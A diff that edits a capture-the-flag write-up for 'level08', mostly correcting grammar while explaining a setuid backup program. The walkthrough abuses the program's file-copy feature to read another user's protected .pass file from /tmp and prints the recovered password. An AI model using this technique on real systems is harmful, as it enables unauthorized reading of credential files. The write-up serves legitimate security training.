@@ -1,6 +1,6 @@
 # Program behavior
 
-We can see that program reports to fail at opening the first argument.
+We can see that the program reports a failure when opening the first argument.
 
 ``` bash
 ./level08 input
@@ -82,7 +82,7 @@ undefined8 main(int param_1,undefined8 *param_2)
 
 ## Code Analysis
 
-Let's take a look at the main functonality of this program
+Let's take a look at the main functionality of this program.
 
 ``` c
  while( true ) {
@@ -93,9 +93,9 @@ Let's take a look at the main functonality of this program
    }
 ```
 
-Copies file from __stream to __fd char by char.
+Copies the file from __stream to __fd character by character.
  
-So lets take a look what are conditions for source(__stream) and destionation(__fd).
+So let's take a look at the conditions for the source (__stream) and destination (__fd).
 
 ``` c
 __stream = fopen((char *)param_2[1],"r");
@@ -106,7 +106,7 @@ __stream = fopen((char *)param_2[1],"r");
    }
 ```
 
-Source is a file on the path given in the first argument.
+The source is a file at the path given in the first argument.
 
  
 ``` c
@@ -128,22 +128,21 @@ builtin_strncpy(local_78,"./backups/",0xb);
    }
 ```
 
-Destination is file on path `./backups/$ARG1`, 
+The destination is a file at the path ./backups/$ARG1. The program prepends ./backups/ to the first argument when constructing the destination path. The open() function uses the O_WRONLY | O_CREAT | O_EXCL flags, meaning it creates a new file for writing but fails if the file already exists. It does not create missing parent directories.
 
-We can also see that programs logs progression into `./backups/.log`.
+We can also see that the program logs its progress into `./backups/.log`.
 
-# Design payload
+# Exploit
 
-In this case we do not need to exploit but use program to copy .pass somewhere we can read it.
+In this case, we do not need to write a payload but exploit the program's functionality to copy .pass somewhere we can read it.
 
-Best location for this is `/tmp`.
+The best location for this is `/tmp`.
 
 ``` bash
 cd /tmp
 ```
 
-Since `open` does not create needed directies we need to prepare them. Since we know `.pass` is on path `/home/users/level09` 
-We create:
+Since `open` does not create the required directories, we need to prepare them. Since we know `.pass` is located at `/home/users/level09`, we create:
 
 ``` bash
 mkdir backups
@@ -152,16 +151,16 @@ mkdir backups/home/users
 mkdir backups/home/users/level09
 ```
 
-After that we only need to call program in level08 to copy .pass from level09 to backups in /tmp.
+After that, we only need to call the level08 program to copy .pass from level09 to backups in /tmp.
 
 ``` bash
 /home/users/level08/level08 /home/users/level09/.pass
 ```
 
-and cat the file:
+And cat the file:
 
 ``` bash
-cat backups/home/users/level09/.pass˛
+cat backups/home/users/level09/.pass
 fjAwpJNs2vvkFLRebEvAQ2hFZ4uQBWfHRsP62d8S
 ```
 
